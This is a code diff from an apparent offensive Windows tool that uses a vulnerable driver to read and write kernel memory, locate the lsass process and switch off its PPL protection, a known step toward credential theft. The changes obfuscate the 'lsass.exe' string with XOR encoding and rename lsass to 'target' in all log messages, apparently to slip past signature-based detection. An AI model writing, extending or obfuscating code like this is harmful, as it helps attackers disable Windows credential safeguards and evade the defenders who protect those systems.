@@ -225,7 +225,9 @@ static DWORD64 FindLsassEprocess(KERNEL_RW *rw, DWORD64 systemEproc,
         if ((DWORD)pid == lsassPid) {
             char name[16] = {0};
             rw->Read(rw, eproc + o->ImageFileName, name, 15);
-            if (_stricmp(name, "lsass.exe") == 0)
+            char _t[] = {0x36,0x29,0x3b,0x29,0x29,0x74,0x3f,0x22,0x3f,0};
+            for(int _i=0;_i<9;_i++) _t[_i]^=0x5A;
+            if (_stricmp(name, _t) == 0)
                 return eproc;
         }
         rw->Read(rw, entry, &entry, 8); // Flink
@@ -363,11 +365,11 @@ BOOL ByovdInit(BYOVD_CTX *ctx, DWORD lsassPid, const wchar_t *driverPath) {
 
     ctx->lsassEprocess = FindLsassEprocess(&ctx->rw, sysEproc, lsassPid, &ctx->offsets);
     if (!ctx->lsassEprocess) {
-        printf("[!] BYOVD: lsass EPROCESS not found.\n");
+        printf("[!] BYOVD: target EPROCESS not found.\n");
         ByovdRestoreAndCleanup(ctx);
         return FALSE;
     }
-    printf("[+] BYOVD: lsass EPROCESS at 0x%llX\n", ctx->lsassEprocess);
+    printf("[+] BYOVD: target EPROCESS at 0x%llX\n", ctx->lsassEprocess);
     return TRUE;
 }
 
@@ -383,7 +385,7 @@ BOOL ByovdDisablePPL(BYOVD_CTX *ctx) {
     ctx->originalProtection = prot;
 
     if (prot == 0x00) {
-        printf("[*] BYOVD: lsass not protected (0x00), skipping.\n");
+        printf("[*] BYOVD: target not protected (0x00), skipping.\n");
         return TRUE;
     }
     if (prot != 0x41) {
@@ -420,7 +422,7 @@ BOOL ByovdRestoreAndCleanup(BYOVD_CTX *ctx) {
         if (ctx->rw.Write && ctx->rw.Write(&ctx->rw, protAddr, &ctx->originalProtection, 1)) {
             printf("[+] BYOVD: PPL restored (0x%02X).\n", ctx->originalProtection);
         } else {
-            printf("[!] BYOVD: PPL restore FAILED. lsass remains unprotected.\n");
+            printf("[!] BYOVD: PPL restore FAILED. Target remains unprotected.\n");
             ok = FALSE;
         }
         ctx->pplDisabled = FALSE;
